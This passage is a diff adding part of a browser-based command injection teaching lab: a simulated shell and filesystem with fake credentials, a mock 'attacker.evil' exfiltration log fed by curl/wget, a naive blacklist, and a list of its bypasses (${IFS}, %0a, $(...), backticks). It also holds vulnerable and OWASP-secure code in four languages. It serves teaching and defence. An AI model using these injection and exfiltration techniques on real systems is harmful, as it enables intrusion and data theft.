+            <div id="right-vfs" class="tab-content" style="padding:16px;overflow-y:auto;">
+                <div class="section-label">
+                    <span>Virtual Linux Server (/)</span>
+                    <span style="font-weight:500;text-transform:none;">Click a file to inspect its contents</span>
+                </div>
+                <div id="vfs-container"></div>
+            </div>
+
+            <!-- TAB 3: OOB SERVER (attacker.evil) -->
+            <div id="right-oob" class="tab-content" style="padding:16px;overflow-y:auto;">
+                <div class="section-label">
+                    <span>Live Access Log — http://attacker.evil</span>
+                    <button class="btn-mini" onclick="clearOobLogs()">Clear log</button>
+                </div>
+                <p style="font-size:0.79rem;color:var(--text-muted);margin-bottom:12px;">
+                    With <strong>Blind Command Injection</strong>, the attacker sees no output on the web page. Using <code>curl</code> or <code>wget</code>, the attacker makes the server itself send an HTTP request to this server with the stolen data in the URL.
+                </p>
+                <div id="oob-container">
+                    <div style="font-family:var(--font-mono);font-size:0.78rem;color:var(--text-dim);padding:12px;background:#050811;border:1px solid var(--border);border-radius:8px;">
+                        [attacker.evil:80] Listening for incoming exfiltration requests...
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB 4: SECURE CODE (OWASP) -->
+            <div id="right-code" class="tab-content" style="padding:16px;overflow-y:auto;">
+                <div class="alert-card alert-success" style="margin-bottom:12px;font-size:0.79rem;">
+                    <strong>OWASP Core Rule against CMDi:</strong> Avoid OS shell calls whenever a native library exists. If you must spawn an external process, <strong>always</strong> pass an argument array without a shell (<code>shell=False</code> / <code>execFile</code> / <code>ProcessBuilder</code>) and validate input against a strict <strong>allowlist</strong>.
+                </div>
+
+                <div class="lang-tabs">
+                    <button id="lang-btn-python" class="lang-btn active" onclick="switchCodeLang('python')">Python</button>
+                    <button id="lang-btn-node" class="lang-btn" onclick="switchCodeLang('node')">Node.js</button>
+                    <button id="lang-btn-php" class="lang-btn" onclick="switchCodeLang('php')">PHP</button>
+                    <button id="lang-btn-java" class="lang-btn" onclick="switchCodeLang('java')">Java</button>
+                </div>
+
+                <div id="code-compare-container" class="code-compare"></div>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- TOAST -->
+    <div id="toast" class="toast" role="status" aria-live="polite"></div>
+
+    <script>
+        /* =========================================================
+           1. VIRTUAL LINUX FILESYSTEM
+           ========================================================= */
+        const DEFAULT_VFS = {
+            "/etc/passwd": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\ninstructor:x:1000:1000:Dr. John Miller:/home/instructor:/bin/bash\nstudent:x:1001:1001:Campus Student:/home/student:/bin/bash",
+            "/app/.env": "APP_ENV=production\nDB_HOST=10.0.4.12\nDB_PASSWORD=Sup3rS3cr3t_Campus_2026!\nJWT_SECRET=univ_sec_9f8e7d6c5b4a3210\nAPI_KEY=sk_live_campus_9981_secret",
+            "/app/config/db.yml": "database:\n  adapter: postgresql\n  host: 10.0.4.12\n  username: campus_admin\n  password: Sup3rS3cr3t_Campus_2026!\n  pool: 10",
+            "/app/docs/exams.csv": "student_id,name,course,grade\n104821,Lisa Jansen,Website Security,8.5\n104822,Mark Baker,Website Security,7.0\n104823,Sarah Miller,Website Security,9.0",
+            "/var/log/auth.log": "Dec  9 19:41:02 campus-ops sshd[1042]: Accepted publickey for instructor from 145.94.12.8\nDec  9 19:45:19 campus-ops sshd[1105]: Failed password for invalid user admin from 185.220.101.4\nDec  9 19:45:24 campus-ops sshd[1105]: Failed password for root from 185.220.101.4\nDec  9 20:01:10 campus-ops sudo: www-data : TTY=unknown ; PWD=/app ; USER=root",
+            "/var/www/public/index.html": "<!DOCTYPE html>\n<html><body><h1>CampusOps Public Status Page</h1><p>All systems operational.</p></body></html>"
+        };
+
+        const ENV_VARS = {
+            USER: "www-data",
+            HOME: "/var/www",
+            PWD: "/app",
+            PATH: "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+            HOSTNAME: "campus-ops",
+            APP_ENV: "production"
+        };
+
+        /* =========================================================
+           2. OWASP CODE EXAMPLES
+           ========================================================= */
+        const CODE_EXAMPLES = {
+            python: {
+                bad: `# VULNERABLE: shell=True spawns /bin/sh -c and executes operators
+import subprocess
+
+def ping_host(host):
+    cmd = f"ping -c 2 {host}"
+    return subprocess.check_output(cmd, shell=True, text=True)`,
+                good: `# SECURE: Allowlist (ipaddress) + argument array with shell=False
+import ipaddress, subprocess
+
+def ping_host(host):
+    # 1. Strict allowlist validation
+    ip = str(ipaddress.ip_address(host))
+    # 2. No shell! Arguments are passed directly to execve()
+    res = subprocess.run(
+        ["/usr/bin/ping", "-c", "2", ip],
+        shell=False, capture_output=True, text=True, timeout=5
+    )
+    return res.stdout`
+            },
+            node: {
+                bad: `// VULNERABLE: child_process.exec() always spawns an OS shell
+const { exec } = require("child_process");
+
+app.post("/api/ping", (req, res) => {
+  exec(\`ping -c 2 \${req.body.host}\`, (err, stdout) => {
+    res.send(stdout);
+  });
+});`,
+                good: `// SECURE: execFile() without shell + strict regex allowlist
+const { execFile } = require("child_process");
+const IP_REGEX = /^(?:\\d{1,3}\\.){3}\\d{1,3}$/;
+
+app.post("/api/ping", (req, res) => {
+  const host = String(req.body.host || "");
+  if (!IP_REGEX.test(host)) return res.status(400).send("Invalid IP");
+
+  execFile("/usr/bin/ping", ["-c", "2", host], { shell: false }, (err, out) => {
+    res.send(out);
+  });
+});`
+            },
+            php: {
+                bad: `<?php
+// VULNERABLE: shell_exec() concatenates user input into /bin/sh
+$host = $_POST['host'];
+$output = shell_exec("ping -c 2 " . $host);
+echo $output;
+?>`,
+                good: `<?php
+// SECURE: filter_var() allowlist + proc_open() without a shell (or native function)
+$host = $_POST['host'] ?? '';
+if (!filter_var($host, FILTER_VALIDATE_IP)) {
+    http_response_code(400);
+    exit("Invalid IP address");
+}
+// Best practice: use proc_open() with an argument array (PHP 7.4+) without a shell
+$proc = proc_open(["/usr/bin/ping", "-c", "2", $host], [1 => ["pipe", "w"]], $pipes);
+echo stream_get_contents($pipes[1]);
+proc_close($proc);
+?>`
+            },
+            java: {
+                bad: `// VULNERABLE: Runtime.exec(String) or explicitly invoking /bin/sh -c
+String cmd = "ping -c 2 " + userHost;
+Process p = Runtime.getRuntime().exec(new String[]{"/bin/sh", "-c", cmd});`,
+                good: `// SECURE: ProcessBuilder with separate arguments + allowlist
+if (!userHost.matches("^[a-zA-Z0-9.-]{1,63}$")) {
+    throw new IllegalArgumentException("Invalid hostname");
+}
+ProcessBuilder pb = new ProcessBuilder("/usr/bin/ping", "-c", "2", userHost);
+pb.redirectErrorStream(true);
+Process p = pb.start(); // Launches /usr/bin/ping directly without a shell`
+            }
+        };
+
+        /* =========================================================
+           3. APPLICATION STATE
+           ========================================================= */
+        const state = {
+            mode: "vulnerable",        // 'vulnerable' | 'blacklist' | 'safe'
+            scenario: "ping",          // 'ping' | 'grep' | 'backup'
+            codeLang: "python",
+            vfs: { ...DEFAULT_VFS },
+            leakedFiles: new Set(),
+            createdFiles: new Set(),
+            oobLogs: [],
+            openVfsPaths: new Set(),
+            isRunning: false
+        };
+
+        /* =========================================================
+           4. INITIALIZATION & UI CONTROLS
+           ========================================================= */
+        function init() {
+            setMode("vulnerable");
+            switchScenario("ping");
+            renderVfs();
+            renderCodeCompare();
+        }
+
+        function setMode(mode) {
+            state.mode = mode;
+            ["vulnerable", "blacklist", "safe"].forEach(m => {
+                document.getElementById("btn-mode-" + m).classList.toggle("active", m === mode);
+            });
+
+            const desc = document.getElementById("mode-description");
+            const pill = document.getElementById("mode-pill");
+            const vizBadge = document.getElementById("viz-badge");
+
+            if (mode === "vulnerable") {
+                desc.innerHTML = "<strong>Mode 1 (Vulnerable):</strong> Input is concatenated directly into <code>/bin/sh -c \"...\"</code> (<code>shell=True</code>). All shell operators (<code>;</code>, <code>&amp;&amp;</code>, <code>|</code>, <code>$(...)</code>, <code>&gt;</code>) are executed.";
+                pill.className = "mode-pill pill-danger";
+                pill.textContent = "/bin/sh -c (shell=True)";
+                vizBadge.textContent = "/bin/sh -c";
+            } else if (mode === "blacklist") {
+                desc.innerHTML = "<strong>Mode 2 (Naive Blacklist):</strong> Blocks <code>;</code>, <code>&amp;&amp;</code>, <code>|</code>, <code>cat</code>, and <code>spaces</code>. <strong>Misses:</strong> <code>$(...)</code>, backticks, <code>%0a</code>/newline, <code>${IFS}</code>, wildcards (<code>?</code>/<code>*</code>), and <code>head</code>/<code>nl</code>!";
+                pill.className = "mode-pill pill-warning";
+                pill.textContent = "BLACKLIST: BYPASSABLE";
+                vizBadge.textContent = "/bin/sh -c + Blacklist";
+            } else {
+                desc.innerHTML = "<strong>Mode 3 (OWASP Secure):</strong> No shell (<code>shell=False</code> / <code>execve</code> argument array) + strict input allowlist (regex). Operators are never interpreted as shell syntax.";
+                pill.className = "mode-pill pill-success";
+                pill.textContent = "execve() + Allowlist";
+                vizBadge.textContent = "execve() argv[]";
+            }
+
+            updateLiveVisualizer();
+        }
+
+        function switchScenario(scen) {
+            state.scenario = scen;
+            ["ping", "grep", "backup"].forEach(s => {
+                document.getElementById("scen-" + s).classList.toggle("active", s === scen);
+                document.getElementById("scen-btn-" + s).classList.toggle("active", s === scen);
+            });
+
+            const ep = document.getElementById("active-endpoint");
+            ep.textContent = scen === "ping" ? "POST /api/ping" : scen === "grep" ? "POST /api/logs/search" : "POST /api/backup";
+            document.getElementById("blind-timer-box").style.display = "none";
+            updateLiveVisualizer();
+        }
+
+        function switchRightTab(tab) {
+            ["trace", "vfs", "oob", "code"].forEach(t => {
+                document.getElementById("right-" + t).classList.toggle("active", t === tab);
+                document.getElementById("right-btn-" + t).classList.toggle("active", t === tab);
+            });
+        }
+
+        function switchCodeLang(lang) {
+            state.codeLang = lang;
+            ["python", "node", "php", "java"].forEach(l => {
+                document.getElementById("lang-btn-" + l).classList.toggle("active", l === lang);
+            });
+            renderCodeCompare();
+        }
+
+        function applyPreset(scen, val) {
+            document.getElementById("input-" + scen).value = val;
+            updateLiveVisualizer();
+        }
+
+        function resetLab() {
+            state.vfs = { ...DEFAULT_VFS };
+            state.leakedFiles.clear();
+            state.createdFiles.clear();
+            state.oobLogs = [];
+            state.openVfsPaths.clear();
+            setMode("vulnerable");
+            applyPreset("ping", "8.8.8.8");
+            applyPreset("grep", "Failed");
+            applyPreset("backup", "exams.csv");
+            switchScenario("ping");
+            renderVfs();
+            renderOobLogs();
+            document.getElementById("response-time-badge").textContent = "0 ms";
+            document.getElementById("blind-timer-box").style.display = "none";
+            document.getElementById("app-output").innerHTML = '<span style="color:var(--text-muted);">Lab has been reset. Choose a preset or enter a command.</span>';
+            document.getElementById("terminal-output").textContent = "www-data@campus-ops:/app$ # Lab reset...";
+            document.getElementById("exit-code-label").textContent = "exit code: -";
+            renderTrace([{ type: "safe", title: "Lab reset", desc: "Filesystem, OOB logs, and traces have been restored to their initial state." }]);
+            showToast("Command Injection Lab has been reset.");
+        }
+
+        function showToast(msg) {
+            const el = document.getElementById("toast");
+            el.textContent = msg;
+            el.classList.add("show");
+            setTimeout(() => el.classList.remove("show"), 2400);
+        }
+
+        function esc(str) {
+            return String(str)
+                .replace(/&/g, "&amp;")
+                .replace(/</g, "&lt;")
+                .replace(/>/g, "&gt;")
+                .replace(/"/g, "&quot;");
+        }
+
+        function getActiveInput() {
+            return document.getElementById("input-" + state.scenario).value;
+        }
+
+        /* =========================================================
+           5. BLACKLIST (MODE 2) & ALLOWLIST (MODE 3)
+           ========================================================= */
+        function checkNaiveBlacklist(raw) {
+            const hits = [];
+            if (raw.includes(";")) hits.push(";");
+            if (raw.includes("&&")) hits.push("&&");
+            if (raw.includes("|")) hits.push("|");
+            if (/\bcat\b/i.test(raw)) hits.push("cat");
+            if (raw.includes(" ")) hits.push("space");
+            return hits;
+        }
+
+        function checkStrictAllowlist(scen, raw) {
+            if (scen === "ping") {
+                return {
+                    ok: /^[a-zA-Z0-9.-]{1,63}$/.test(raw) && !raw.startsWith("-"),
+                    rule: "^[a-zA-Z0-9.-]{1,63}$ (IP address or domain name only)"
+                };
+            }
+            if (scen === "grep") {
+                return {
+                    ok: /^[a-zA-Z0-9 _.-]{1,40}$/.test(raw),
+                    rule: "^[a-zA-Z0-9 _.-]{1,40}$ (alphanumeric search term only)"
+                };
+            }
+            return {
+                ok: /^[a-zA-Z0-9._-]{1,40}$/.test(raw) && !raw.includes(".."),
+                rule: "^[a-zA-Z0-9._-]{1,40}$ (safe filename only)"
+            };
+        }
+
+        /* =========================================================
+           6. LIVE SHELL COMMAND VISUALIZER
+           ========================================================= */
+        function highlightShellInput(raw, isQuoted) {
+            // Find first injection trigger
+            const triggerRegex = isQuoted
+                ? /("|`|(\$\()|[\r\n]|%0a)/i
+                : /(;|&&|\|\||\||`|(\$\()|>|[\r\n]|%0a)/i;
+
+            const m = raw.match(triggerRegex);
+            if (!m) {
+                return { html: `<span class="sh-safe-arg">${esc(raw)}</span>`, commentedRest: false, hasInjection: false };
+            }
+
+            const idx = m.index;
+            const safePart = raw.slice(0, idx);
+            const injectPart = raw.slice(idx);
+
+            // Check for comment # in the injected portion
+            const hashIdx = injectPart.indexOf("#");
+            if (hashIdx !== -1) {
+                const codePart = injectPart.slice(0, hashIdx);
+                const commentPart = injectPart.slice(hashIdx);
+                return {
+                    html: `${safePart ? `<span class="sh-safe-arg">${esc(safePart)}</span>` : ""}<span class="sh-inject">${esc(codePart)}<span class="inline-tag tag-inject">CODE INJECTION</span></span><span class="sh-comment">${esc(commentPart)}</span>`,
+                    commentedRest: true,
+                    hasInjection: true
+                };
+            }
+
+            return {
+                html: `${safePart ? `<span class="sh-safe-arg">${esc(safePart)}</span>` : ""}<span class="sh-inject">${esc(injectPart)}<span class="inline-tag tag-inject">CODE INJECTION</span></span>`,
+                commentedRest: false,
+                hasInjection: true
+            };
+        }
+
+        function updateLiveVisualizer() {
+            const container = document.getElementById("shell-visualizer");
+            const raw = getActiveInput();
+
+            if (state.mode === "safe") {
+                const allow = checkStrictAllowlist(state.scenario, raw);
+                let bin = "/usr/bin/ping";
+                let args = ["ping", "-c", "2", raw];
+                if (state.scenario === "grep") {
+                    bin = "/usr/bin/grep";
+                    args = ["grep", "-i", "--", raw, "/var/log/auth.log"];
+                } else if (state.scenario === "backup") {
+                    bin = "/usr/bin/tar";
+                    args = ["tar", "-czf", "/tmp/backup.tar.gz", "/app/docs/" + raw];
+                }
+
+                const argsHtml = args.map((a, i) => {
+                    const isUser = (state.scenario === "ping" && i === 3) || (state.scenario === "grep" && i === 3) || (state.scenario === "backup" && i === 3);
+                    return `<span class="argv-pill ${isUser ? 'user-arg' : ''}">"${esc(a)}"</span>`;
+                }).join("");
+
+                container.innerHTML = `
+                    <div class="execve-card">
+                        <div class="execve-title">Direct OS Call Without Shell (shell=False / execve)</div>
+                        <div style="margin-bottom:8px;">
+                            <span style="color:#7dd3fc;font-weight:700;">execve</span>(<span style="color:#fde047;">"${bin}"</span>, [ ${argsHtml} ])
+                        </div>
+                        <div style="font-family:var(--font-sans);font-size:0.77rem;color:var(--text-muted);">
+                            <strong>No</strong> <code>/bin/sh</code> is spawned. Shell characters like <code>;</code>, <code>|</code>, or <code>$(...)</code> have zero special meaning and are passed as literal text to <code>${bin}</code>.
+                        </div>
+                    </div>
+                    <div class="blacklist-preview" style="border-color:${allow.ok ? 'var(--success-border)' : 'var(--info-border)'};background:${allow.ok ? 'var(--success-bg)' : 'var(--info-bg)'};">
+                        <strong style="color:${allow.ok ? '#6ee7b7' : '#93c5fd'};">
+                            ${allow.ok ? '✅ Allowlist Validation: Valid input' : '🛡️ Allowlist Validation: Input rejected before spawning process!'}
+                        </strong>
+                        <div style="font-size:0.75rem;margin-top:2px;color:var(--text-muted);">Rule: <code>${esc(allow.rule)}</code></div>
+                    </div>`;
+                return;
+            }
+
+            // Mode 1 & 2: /bin/sh -c "..."
+            const isQuoted = state.scenario === "grep";
+            const viz = highlightShellInput(raw, isQuoted);
+            let fullCmdHtml = "";
+
+            if (state.scenario === "ping") {
+                fullCmdHtml = `<span class="sh-prefix">/bin/sh -c "</span><span class="sh-base">ping -c 2 </span>${viz.html}<span class="sh-prefix">"</span>`;
+            } else if (state.scenario === "grep") {
+                const tail = `" /var/log/auth.log`;
+                const tailHtml = viz.commentedRest
+                    ? `<span class="sh-comment">${esc(tail)}<span class="inline-tag tag-ignored">IGNORED</span></span>`
+                    : `<span class="sh-base">${esc(tail)}</span>`;
+                fullCmdHtml = `<span class="sh-prefix">/bin/sh -c '</span><span class="sh-base">grep -i "</span>${viz.html}${tailHtml}<span class="sh-prefix">'</span>`;
+            } else {
+                fullCmdHtml = `<span class="sh-prefix">/bin/sh -c "</span><span class="sh-base">tar -czf /tmp/backup.tar.gz /app/docs/</span>${viz.html}<span class="sh-prefix">"</span>`;
+            }
+
+            let blacklistHtml = "";
+            if (state.mode === "blacklist") {
+                const hits = checkNaiveBlacklist(raw);
+                if (hits.length > 0) {
+                    blacklistHtml = `
+                        <div class="blacklist-preview">
+                            <strong style="color:#fcd34d;">🛡️ Naive Blacklist (Blocked):</strong>
+                            Forbidden character/word detected: <code>${hits.join(", ")}</code>.
+                        </div>`;
+                } else {
+                    blacklistHtml = `
+                        <div class="blacklist-preview" style="${viz.hasInjection ? 'border-color:var(--danger-border);background:var(--danger-bg);' : ''}">
+                            <strong style="color:${viz.hasInjection ? '#fca5a5' : '#fcd34d'};">
+                                ${viz.hasInjection ? '⚠️ Blacklist Bypassed! (Passed through to /bin/sh)' : '✓ Naive Blacklist: No forbidden tokens found'}
+                            </strong>
+                            ${viz.hasInjection ? '<div style="font-size:0.75rem;margin-top:2px;">No <code>;</code>, <code>&amp;&amp;</code>, <code>|</code>, <code>cat</code>, or space present — yet the shell injection still succeeds!</div>' : ''}
+                        </div>`;
+                }
+            }
+
+            container.innerHTML = `
+                <div class="shell-viz-box">${fullCmdHtml}</div>
+                <div class="legend-row">
+                    <span class="legend-item"><span class="dot" style="background:#7dd3fc;"></span>Base Command</span>
+                    <span class="legend-item"><span class="dot" style="background:#10b981;"></span>Normal Input</span>
+                    <span class="legend-item"><span class="dot" style="background:#ef4444;"></span>Injected Shell Code</span>
+                    <span class="legend-item"><span class="dot" style="background:#64748b;"></span>Commented Out (#)</span>
+                </div>
+                ${blacklistHtml}`;
+        }
+
+        /* =========================================================
+           7. DYNAMIC MINI LINUX SHELL ENGINE
+           ========================================================= */
+        function resolveWildcards(arg) {
+            if (!arg.includes("*") && !arg.includes("?")) return [arg];
+            const regexStr = "^" + arg
+                .replace(/[.+^${}()|[\]\\]/g, "\\$&")
+                .replace(/\*/g, ".*")
+                .replace(/\?/g, ".") + "$";
+            const re = new RegExp(regexStr);
+            const matches = Object.keys(state.vfs).filter(p => re.test(p));
+            return matches.length > 0 ? matches : [arg];
+        }
+
+        function stripQuotesInToken(tok) {
+            return tok.replace(/['"]/g, "");
+        }
+
+        function tokenizeCommand(cmdStr) {
+            // Replace ${IFS} with a space
+            const expanded = cmdStr.replace(/\$\{IFS\}/g, " ").replace(/\$IFS/g, " ");
+            const tokens = [];
+            let cur = "";
+            let quoteChar = null;
+
+            for (let i = 0; i < expanded.length; i++) {
+                const ch = expanded[i];
+                if (quoteChar) {
+                    if (ch === quoteChar) quoteChar = null;
+                    else cur += ch;
+                } else if (ch === "'" || ch === '"') {
+                    quoteChar = ch;
+                } else if (/\s/.test(ch)) {
+                    if (cur.length > 0) {
+                        tokens.push(cur);
+                        cur = "";
+                    }
+                } else {
+                    cur += ch;
+                }
+            }
+            if (cur.length > 0) tokens.push(cur);
+            return tokens;
+        }
+
+        function readVfsFile(path, isInjected) {
+            if (Object.prototype.hasOwnProperty.call(state.vfs, path)) {
+                if (isInjected) {
+                    state.leakedFiles.add(path);
+                }
+                return { ok: true, content: state.vfs[path] };
+            }
+            return { ok: false, content: `file not found: ${path}` };
+        }
+
+        // Execute a single OS command (without chaining operators)
+        function runSingleCommand(rawCmd, stdin, ctx) {
+            let cmd = rawCmd.trim();
+            if (!cmd) return { stdout: "", exitCode: 0 };
+
+            // Check for output redirection: > /path/to/file
+            let redirectTarget = null;
+            const redirMatch = cmd.match(/^(.*?)>\s*([^\s]+)\s*$/);
+            if (redirMatch) {
+                cmd = redirMatch[1].trim();
+                redirectTarget = stripQuotesInToken(redirMatch[2].trim());
+            }
+
+            const rawTokens = tokenizeCommand(cmd);
+            if (rawTokens.length === 0) return { stdout: "", exitCode: 0 };
+
+            const bin = stripQuotesInToken(rawTokens[0]);
+            const args = [];
+            for (let i = 1; i < rawTokens.length; i++) {
+                const expandedList = resolveWildcards(rawTokens[i]);
+                args.push(...expandedList);
+            }
+
+            ctx.executedProcesses.push(`${bin} ${args.join(" ")}`.trim());
+            const isInjected = ctx.isInjected || bin !== ctx.baseBin;
+
+            let stdout = "";
+            let exitCode = 0;
+
+            switch (bin) {
+                case "ping": {
+                    const host = args[args.length - 1] || "";
+                    if (!host || host.startsWith("-")) {
+                        stdout = "ping: usage error: Destination address required";
+                        exitCode = 2;
+                    } else if (/^[a-zA-Z0-9.-]+$/.test(host)) {
+                        stdout = `PING ${host} (${host === "localhost" ? "127.0.0.1" : host}) 56(84) bytes of data.\n64 bytes from ${host}: icmp_seq=1 ttl=57 time=11.4 ms\n64 bytes from ${host}: icmp_seq=2 ttl=57 time=11.8 ms\n--- ${host} ping statistics ---\n2 packets transmitted, 2 received, 0% packet loss`;
+                    } else {
+                        stdout = `ping: ${host}: Name or service not known`;
+                        exitCode = 2;
+                    }
+                    break;
+                }
+                case "grep": {
+                    const nonFlags = args.filter(a => !a.startsWith("-"));
+                    const pattern = nonFlags[0] || "";
+                    const filePath = nonFlags[1] || "/var/log/auth.log";
+                    const f = readVfsFile(filePath, isInjected && filePath !== "/var/log/auth.log");
+                    if (!f.ok) {
+                        stdout = `grep: ${filePath}: No such file or directory`;
+                        exitCode = 2;
+                    } else {
+                        const lines = f.content.split("\n").filter(l => l.toLowerCase().includes(pattern.toLowerCase()));
+                        stdout = lines.join("\n");
+                        exitCode = lines.length > 0 ? 0 : 1;
+                    }
+                    break;
+                }
+                case "tar": {
+                    const targetPath = args[args.length - 1] || "";
+                    if (Object.prototype.hasOwnProperty.call(state.vfs, targetPath)) {
+                        stdout = `tar: Removing leading '/' from member names\n${targetPath}`;
+                        exitCode = 0;
+                    } else {
+                        stdout = `tar: ${targetPath}: Cannot stat: No such file or directory`;
+                        exitCode = 2;
+                    }
+                    break;
+                }
+                case "id":
+                    stdout = "uid=33(www-data) gid=33(www-data) groups=33(www-data),100(campus-app)";
+                    break;
+                case "whoami":
+                    stdout = "www-data";
+                    break;
+                case "hostname":
+                    stdout = "campus-ops.univ.local";
+                    break;
+                case "uname":
+                    stdout = args.includes("-a")
+                        ? "Linux campus-ops 6.1.0-18-amd64 #1 SMP x86_64 GNU/Linux"
+                        : "Linux";
+                    break;
+                case "pwd":
+                    stdout = "/app";
+                    break;
+                case "env":
+                    stdout = Object.entries(ENV_VARS).map(([k, v]) => `${k}=${v}`).join("\n");
+                    break;
+                case "echo":
+                    stdout = args.join(" ");
+                    break;
+                case "ls": {
+                    const dir = args.find(a => !a.startsWith("-")) || "/app";
+                    const normDir = dir.endsWith("/") ? dir : dir + "/";
+                    const matches = Object.keys(state.vfs)
+                        .filter(p => p.startsWith(normDir) || dir === "/")
+                        .map(p => p);
+                    stdout = matches.length > 0 ? matches.join("\n") : `ls: cannot access '${dir}': No such file or directory`;
+                    exitCode = matches.length > 0 ? 0 : 2;
+                    break;
+                }
+                case "cat":
+                case "head":
+                case "tail":
+                case "nl":
+                case "tac": {
+                    const fileArg = args.find(a => !a.startsWith("-"));
+                    let content = "";
+                    if (fileArg) {
+                        const res = readVfsFile(fileArg, true);
+                        if (!res.ok) {
+                            stdout = `${bin}: ${fileArg}: No such file or directory`;
+                            exitCode = 1;
+                            break;
+                        }
+                        content = res.content;
+                    } else if (stdin) {
+                        content = stdin;
+                    } else {
+                        stdout = `${bin}: missing file operand`;
+                        exitCode = 1;
+                        break;
+                    }
+
+                    const lines = content.split("\n");
+                    if (bin === "head") stdout = lines.slice(0, 10).join("\n");
+                    else if (bin === "tail") stdout = lines.slice(-10).join("\n");
+                    else if (bin === "nl") stdout = lines.map((l, idx) => `     ${idx + 1}\t${l}`).join("\n");
+                    else if (bin === "tac") stdout = [...lines].reverse().join("\n");
+                    else stdout = content;
+                    break;
+                }
+                case "base64": {
+                    const fileArg = args.find(a => !a.startsWith("-"));
+                    let txt = stdin || "";
+                    if (fileArg) {
+                        const res = readVfsFile(fileArg, true);
+                        if (res.ok) txt = res.content;
+                    }
+                    try { stdout = btoa(unescape(encodeURIComponent(txt))); }
+                    catch (e) { stdout = btoa(txt); }
+                    break;
+                }
+                case "sleep": {
+                    const secs = Math.min(5, Math.max(1, parseFloat(args[0]) || 1));
+                    ctx.sleepMs += secs * 1000;
+                    stdout = "";
+                    break;
+                }
+                case "curl":
+                case "wget": {
+                    const url = args.find(a => a.startsWith("http://") || a.startsWith("https://")) || args[0] || "";
+                    if (url.includes("attacker.evil")) {
+                        logOobHit(url, bin);
+                        stdout = `HTTP/1.1 200 OK (request sent to ${url})`;
+                    } else if (url) {
+                        stdout = `${bin}: connected to ${url}`;
+                    } else {
+                        stdout = `${bin}: no URL specified`;
+                        exitCode = 1;
+                    }
+                    break;
+                }
+                default:
+                    stdout = `/bin/sh: 1: ${bin}: not found`;
+                    exitCode = 127;
+            }
+
+            // Write to virtual file on > redirect
+            if (redirectTarget) {
+                state.vfs[redirectTarget] = stdout || "(empty output)";
+                state.createdFiles.add(redirectTarget);
+                ctx.createdFiles.push(redirectTarget);
+                stdout = ""; // Redirect consumes stdout
+            }
+
+            return { stdout, exitCode };
+        }
+
+        // Process $(...) and `...` recursively (innermost first!)
+        function resolveSubstitutions(str, ctx) {
+            let current = str;
+            let guard = 0;
+
+            // Convert backticks to $(...) first
+            current = current.replace(/`([^`]+)`/g, "$($1)");
+
+            while (/\$\([^()$]+\)/.test(current) && guard < 10) {
+                guard++;
+                current = current.replace(/\$\(([^()$]+)\)/g, (_, innerCmd) => {
+                    ctx.isInjected = true;
+                    const res = executeShellLine(innerCmd, ctx);
+                    return res.stdout.replace(/\r?\n/g, " ").trim();
+                });
+            }
+            return current;
+        }
+
+        // Split shell line on ;, &&, ||, \n outside single quotes
+        function splitChain(line) {
+            const parts = [];
+            let cur = "";
+            let op = "start";
+            let inSingle = false;
+            let inDouble = false;
+
+            for (let i = 0; i < line.length; i++) {
+                const ch = line[i];
+                const next = line[i + 1];
+
+                if (ch === "'" && !inDouble) { inSingle = !inSingle; cur += ch; continue; }
+                if (ch === '"' && !inSingle) { inDouble = !inDouble; cur += ch; continue; }
+
+                if (!inSingle && !inDouble) {
+                    if (ch === "#") break; // Shell comment
+                    if (ch === "\n" || ch === ";") {
+                        parts.push({ op, cmd: cur.trim() });
+                        cur = "";
+                        op = ";";
+                        continue;
+                    }
+                    if (ch === "&" && next === "&") {
+                        parts.push({ op, cmd: cur.trim() });
+                        cur = "";
+                        op = "&&";
+                        i++;
+                        continue;
+                    }
+                    if (ch === "|" && next === "|") {
+                        parts.push({ op, cmd: cur.trim() });
+                        cur = "";
+                        op = "||";
+                        i++;
+                        continue;
+                    }
+                }
+                cur += ch;
+            }
+            if (cur.trim()) parts.push({ op, cmd: cur.trim() });
+            return parts;
+        }
+
+        function splitPipes(segment) {
+            const stages = [];
+            let cur = "";
+            let inSingle = false;
+            let inDouble = false;
+            for (let i = 0; i < segment.length; i++) {
+                const ch = segment[i];
+                if (ch === "'" && !inDouble) { inSingle = !inSingle; cur += ch; continue; }
+                if (ch === '"' && !inSingle) { inDouble = !inDouble; cur += ch; continue; }
+                if (!inSingle && !inDouble && ch === "|") {
+                    stages.push(cur.trim());
+                    cur = "";
+                    continue;
+                }
+                cur += ch;
+            }
+            if (cur.trim()) stages.push(cur.trim());
+            return stages;
+        }
+
+        function executeShellLine(rawLine, ctx) {
+            // Normalize %0a and literal \n to real newlines
+            const normalized = rawLine.replace(/%0a/gi, "\n").replace(/\\n/g, "\n");
+            // Resolve command substitutions
+            const withSubst = resolveSubstitutions(normalized, ctx);
+            const segments = splitChain(withSubst);
+
+            let combinedOut = [];
+            let lastExit = 0;
+
+            for (const seg of segments) {
+                if (!seg.cmd) continue;
+                if (seg.op === "&&" && lastExit !== 0) continue;
+                if (seg.op === "||" && lastExit === 0) continue;
+
+                const pipeStages = splitPipes(seg.cmd);
+                let pipeData = "";
+                for (let s = 0; s < pipeStages.length; s++) {
+                    const res = runSingleCommand(pipeStages[s], pipeData, ctx);
+                    pipeData = res.stdout;
+                    lastExit = res.exitCode;
+                }
+                if (pipeData) combinedOut.push(pipeData);
+            }
+
+            return { stdout: combinedOut.join("\n"), exitCode: lastExit };
+        }
+
+        /* =========================================================
+           8. EXECUTE ACTIVE SCENARIO
+           ========================================================= */
+        function executeActiveScenario(e) {
+            e.preventDefault();
+            if (state.isRunning) return;
+
+            const scen = state.scenario;
+            const rawInput = getActiveInput();
+            const steps = [];
+            const startTime = performance.now();
+
+            steps.push({
+                type: "safe",
+                title: `HTTP POST received on ${scen === 'ping' ? '/api/ping' : scen === 'grep' ? '/api/logs/search' : '/api/backup'}`,
+                desc: `User input: "${rawInput.replace(/\n/g, '\\n')}"`,
+                code: `Active security mode: ${state.mode}`
+            });
+
+            // MODE 3: SECURE (shell=False + Allowlist)
+            if (state.mode === "safe") {
+                const allow = checkStrictAllowlist(scen, rawInput);
+                if (!allow.ok) {
+                    steps.push({
+                        type: "blocked",
+                        title: "Blocked by Strict Allowlist (OWASP)",
+                        desc: "The input does not match the allowed pattern and is rejected before any OS process is spawned.",
+                        code: allow.rule
+                    });
+                    finishExecution({
+                        stdout: "",
+                        exitCode: 400,
